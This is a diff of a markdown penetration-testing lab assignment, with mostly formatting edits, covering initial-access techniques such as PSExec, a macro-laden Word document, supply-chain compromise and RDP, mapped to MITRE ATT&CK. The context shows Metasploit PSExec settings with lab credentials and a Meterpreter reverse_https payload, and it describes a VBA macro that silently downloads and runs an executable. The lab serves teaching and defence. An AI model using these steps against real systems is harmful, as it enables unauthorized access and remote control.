@@ -21,7 +21,7 @@ Initial access is a critical phase in the cyber kill chain. Threat actors use mu
     
 - **Credential-Based Access (PSExec):** Stolen credentials can be leveraged with tools like Sysinternals PSExec to execute commands on remote systems. Metasploit provides a PSExec module that authenticates via SMB and deploys a Meterpreter session, mimicking lateral movement techniques used by threat actors who have harvested credentials from a compromised environment.  
     
-- **Remote Desktop Protocol (RDP):** RDP provides graphical remote access to Windows systems. While RDP is more commonly documented as a lateral movement technique (T1021.001), threat actors also use it for initial access when they obtain valid credentials through phishing or credential dumps. Groups such as Scattered Spider, LAPSUS\$, and Wizard Spider have leveraged compromised credentials for RDP-based access. RDP sessions blend with legitimate remote administration activity, making detection difficult.
+- **Remote Desktop Protocol (RDP):** RDP provides graphical remote access to Windows systems. While RDP is more commonly documented as a lateral movement technique (T1021.001), threat actors also use it for initial access when they obtain valid credentials through phishing or credential dumps. Groups such as Scattered Spider, LAPSUS$, and Wizard Spider have leveraged compromised credentials for RDP-based access. RDP sessions blend with legitimate remote administration activity, making detection difficult.
 
 **MITRE ATT\&CK Reference:**
 
@@ -240,7 +240,7 @@ exploit
 
 #### Simple: The macro is written in VBA and named AutoOpen, which means it runs automatically when the Word document is opened and macros are enabled. It downloads an executable file from the attacker's URL and saves it as launcher.exe in the user's Documents folder. It then uses WScript.Shell to run the file in the background without showing a window to the user. In simple terms, the process is: the user opens a Word document, the macro runs automatically, downloads a file, saves it to the computer, and launches it silently. The user only needs to open the document, while the macro handles the rest without making it obvious that a program is running.
 
-5. the MITRE ATT\&CK technique ID.
+5. the MITRE ATT&CK technique ID.
 #### The execution itself maps to T1059.005 (Command and Scripting Interpreter: Visual Basic), because it's VBA (Visual Basic for Applications) doing the work. That pairs with T1204.002 (User Execution: Malicious File) for the victim opening the document, and the delivery sits under T1566.001 (Phishing: Spearphishing Attachment).
 
 **Questions to Answer:**  
@@ -457,7 +457,7 @@ sudo systemctl enable --now ssh
 
 | |
 | :---- |
-| 3. The MITRE ATT\&CK technique ID:  
+| 3. The MITRE ATT&CK technique ID:  
 * The main one for this task is T1195.002 (Supply Chain Compromise: Compromise Software Supply Chain)
 
 **Questions to Answer:**  
@@ -516,7 +516,7 @@ netsh advfirewall set allprofiles state on
 
 
 
-**Steps:**
+### **Steps:**
 
 4. Search for and configure the PSExec module in Metasploit
 * On my Kali attack VM, launch `msfconsole`:
@@ -535,7 +535,7 @@ set RHOSTS 10.0.17.50
 set SMBUSER champuser
 set SMBPASS Ch@mpl@1n!25
 ```
-6. Use a Meterpreter payload: `windows/x64/meterpreter/reverse\_https`:
+6. Use a Meterpreter payload: `windows/x64/meterpreter/reverse_https`:
 ```
 set PAYLOAD windows/x64/meterpreter/reverse_https
 ```
@@ -644,16 +644,16 @@ exploit
 
 |⚠️ NOTE ⚠️|
 | :---- |
-| RDP is one of the most commonly abused remote access protocols. While primarily documented as a lateral movement technique (T1021.001), threat actors also leverage stolen credentials for RDP-based initial access. Groups such as Scattered Spider and LAPSUS\$ have used compromised credentials to authenticate via RDP for interactive, graphical access. Unlike command-line tools, RDP sessions appear similar to legitimate remote administration activity. |
+| RDP is one of the most commonly abused remote access protocols. While primarily documented as a lateral movement technique (T1021.001), threat actors also leverage stolen credentials for RDP-based initial access. Groups such as Scattered Spider and LAPSUS$ have used compromised credentials to authenticate via RDP for interactive, graphical access. Unlike command-line tools, RDP sessions appear similar to legitimate remote administration activity. |
 
 1. Enable Remote Desktop on your Windows 10 VM through System Properties or Group Policy  
 2. Verify RDP is listening on port 3389 using the command below on Windows 10:   
      
-   **netstat \-an | findstr 3389**  
+   **netstat -an | findstr 3389**  
      
    If no output, double-check that you enabled RDP.
 
-**Steps:**
+### **Steps:**
 
 1. From your attack VM, use **xfreerdp3** or equivalent RDP client to connect to the Windows 10 VM  
 2. Authenticate using the champuser credentials  
@@ -662,6 +662,12 @@ exploit
 
 |⚠️ Tech Journal Submission ⚠️|
 | :---- |
-| Submit the following:  (1) a video of the RDP client connection command from the attack VM through to the desktop appearing with a brief exploration of the remote desktop to prove interactive access,  (2) an explanation of how RDP is used by threat actors for initial access and lateral movement, and  (3) the MITRE ATT\&CK technique ID.  **Questions to Answer:** How does an RDP session differ from a Meterpreter session in terms of attacker capabilities? Why is RDP a preferred method for attackers who want to interact with a graphical environment?  What network monitoring indicators would suggest unauthorized RDP access? How can organizations restrict RDP access to reduce the attack surface? |
+| Submit the following:  
+1. a video of the RDP client connection command from the attack VM through to the desktop appearing with a brief exploration of the remote desktop to prove interactive access,  
+2. an explanation of how RDP is used by threat actors for initial access and lateral movement, and  
+3. the MITRE ATT&CK technique ID.  
 
-[image1]: 
+**Questions to Answer:** 
+1. How does an RDP session differ from a Meterpreter session in terms of attacker capabilities? 
+2. Why is RDP a preferred method for attackers who want to interact with a graphical environment?  
+3. What network monitoring indicators would suggest unauthorized RDP access? How can organizations restrict RDP access to reduce the attack surface? 
